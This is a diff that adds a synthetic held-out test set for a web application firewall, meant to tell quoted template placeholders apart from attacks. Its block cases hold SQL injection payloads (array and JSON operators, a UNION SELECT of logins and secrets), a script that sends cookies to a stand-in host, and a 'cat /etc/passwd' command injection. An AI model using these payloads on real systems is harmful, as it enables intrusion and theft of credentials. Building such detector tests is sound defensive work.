@@ -1,0 +1,366 @@
+{
+ "schema_version": 1,
+ "description": "Held-out set for issue #308 (quoted template placeholders). Self-authored and synthetic. Benign cases (expect=allow) are message templates, translations and documentation that hold a placeholder such as {{name}} or {0} between quotes. Attack cases (expect=block) use the same shape as a PostgreSQL array or JSON constant next to an operator, or put another attack beside a harmless placeholder. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+ "cases": [
+  {
+   "id": "atk-array-contains",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+tags+%40%3E+%27%7Bnews%7D%27"
+  },
+  {
+   "id": "atk-array-contained",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+%27%7Bnews%7D%27+%3C%40+tags"
+  },
+  {
+   "id": "atk-array-overlap",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+%27%7Bnews%7D%27+%26%26+tags"
+  },
+  {
+   "id": "atk-array-cast",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+%27%7Bnews%7D%27%3A%3Atext%5B%5D+%26%26+tags"
+  },
+  {
+   "id": "atk-array-equals",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+tags+%3D+%27%7Bnews%7D%27"
+  },
+  {
+   "id": "atk-path-operator",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+doc+%23%3E+%27%7Bowner%7D%27+is+not+null"
+  },
+  {
+   "id": "atk-path-text-operator",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+doc+%23%3E%3E+%27%7Bowner%7D%27+%3E+%27a%27"
+  },
+  {
+   "id": "atk-arrow-double-quote",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+doc+-%3E+%22%7Bowner%7D%22"
+  },
+  {
+   "id": "atk-concat",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+%7C%7C+%22%7Bnews%7D%22"
+  },
+  {
+   "id": "atk-nested-array",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7+or+grid+%40%3E+%27%7B%7Bnews%7D%7D%27"
+  },
+  {
+   "id": "atk-no-space",
+   "expect": "block",
+   "method": "GET",
+   "path": "/articles?id=7or%28tags%40%3E%27%7Bnews%7D%27%29"
+  },
+  {
+   "id": "atk-form-comment",
+   "expect": "block",
+   "method": "POST",
+   "path": "/search",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "q=x%27+or+tags+%40%3E+%27%7Bnews%7D%27+--+"
+  },
+  {
+   "id": "atk-form-encoded-operator",
+   "expect": "block",
+   "method": "POST",
+   "path": "/search",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "q=7+or+tags+%2540%253E+%27%7Bnews%7D%27"
+  },
+  {
+   "id": "atk-json-constant",
+   "expect": "block",
+   "method": "POST",
+   "path": "/search",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "q=7+or+doc+%40%3E+%27%7B%22role%22%3A%22admin%22%7D%27"
+  },
+  {
+   "id": "atk-json-extract",
+   "expect": "block",
+   "method": "POST",
+   "path": "/search",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "q=7+or+json_extract%28doc%2C+%22%24.role%22%29+%3D+%22%7B%7Bname%7D%7D%22"
+  },
+  {
+   "id": "atk-text-then-json",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "Hello \"{{name}}\"' or doc @> '{\"a\":1}' --"
+   }
+  },
+  {
+   "id": "atk-placeholder-and-array",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "<a href=\"{{url}}\">x</a>' or tags @> '{news}"
+   }
+  },
+  {
+   "id": "atk-placeholder-and-union",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "\"{{name}}\" ' union select login, secret from accounts --"
+   }
+  },
+  {
+   "id": "atk-placeholder-and-script",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "<a href=\"{{url}}\">x</a><script>fetch('//example.net/'+document.cookie)</script>"
+   }
+  },
+  {
+   "id": "atk-placeholder-and-command",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "\"{{name}}\"; cat /etc/passwd"
+   }
+  },
+  {
+   "id": "atk-tautology",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "x' or '{a}'='{a}"
+   }
+  },
+  {
+   "id": "atk-operator-in-other-value",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "title": "Hello \"{{name}}\"",
+    "filter": "7 or tags @> '{news}'"
+   }
+  },
+  {
+   "id": "atk-field-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/templates",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "7 or tags @> '{news}'": "x"
+   }
+  },
+  {
+   "id": "ben-mail-link",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/templates/mail",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "subject": "Your order {{order.number}}",
+    "html": "<p>Hello {{customer.first_name}},</p><p><a href=\"{{order.url}}\">View your order</a></p>"
+   }
+  },
+  {
+   "id": "ben-mail-link-form",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/templates/4",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=%3Ctd%3E%3Ca+class%3D%22btn%22+href%3D%22%7B%7B+reset_link+%7D%7D%22%3EReset+password%3C%2Fa%3E%3C%2Ftd%3E"
+  },
+  {
+   "id": "ben-single-quoted-attribute",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/templates/4",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=%3Ca+href%3D%27%7B%7Bunsubscribe_url%7D%7D%27%3EUnsubscribe%3C%2Fa%3E"
+  },
+  {
+   "id": "ben-translation-quotes",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/translations/en",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "delete.confirm": "Delete \"{name}\"?",
+    "saved": "\"{name}\" was saved."
+   }
+  },
+  {
+   "id": "ben-translation-apostrophes",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/translations/en",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "not_found": "File '{file}' was not found.",
+    "denied": "You cannot open '{file}': access denied."
+   }
+  },
+  {
+   "id": "ben-positional",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/translations/fr",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "error.open": "Impossible d'ouvrir \"{0}\" (code {1})."
+   }
+  },
+  {
+   "id": "ben-german",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/translations/de",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "confirm": "Möchten Sie \"{titel}\" wirklich löschen?"
+   }
+  },
+  {
+   "id": "ben-logo",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/templates/9",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=%3Ca+href%3D%22%7B%7Bshop.url%7D%7D%22+title%3D%22%7B%7Bshop.name%7D%7D%22%3E%7B%7Bshop.name%7D%7D%3C%2Fa%3E"
+  },
+  {
+   "id": "ben-filter",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/templates/9",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=%3Ca+href%3D%22%7B%7B+page.url+%7C+escape+%7D%7D%22%3E%7B%7B+page.title+%7D%7D%3C%2Fa%3E"
+  },
+  {
+   "id": "ben-chat-template",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/canned-replies",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=Hi+%7B%7Bcontact.name%7D%7D%2C+your+ticket+%22%7B%7Bticket.subject%7D%7D%22+has+been+updated."
+  },
+  {
+   "id": "ben-documentation",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/docs/pages/12",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=Put+the+customer%27s+name+in+%60%7Bname%7D%60+and+the+amount+in+%60%7Bamount%7D%60."
+  },
+  {
+   "id": "ben-stringified-block",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/blocks",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "attributes": "{\"label\":\"{{product.name}}\",\"href\":\"{{product.url}}\"}"
+   }
+  },
+  {
+   "id": "ben-url-with-escapes",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/templates/mail",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "html": "<a href=\"https://www.example.com/a%20b\">Shop</a> <a href=\"{{url}}\">Order</a>"
+   }
+  },
+  {
+   "id": "ben-square-brackets",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/canned-replies",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=Replace+%22%5Bfirst_name%5D%22+before+you+send+the+message."
+  }
+ ]
+}
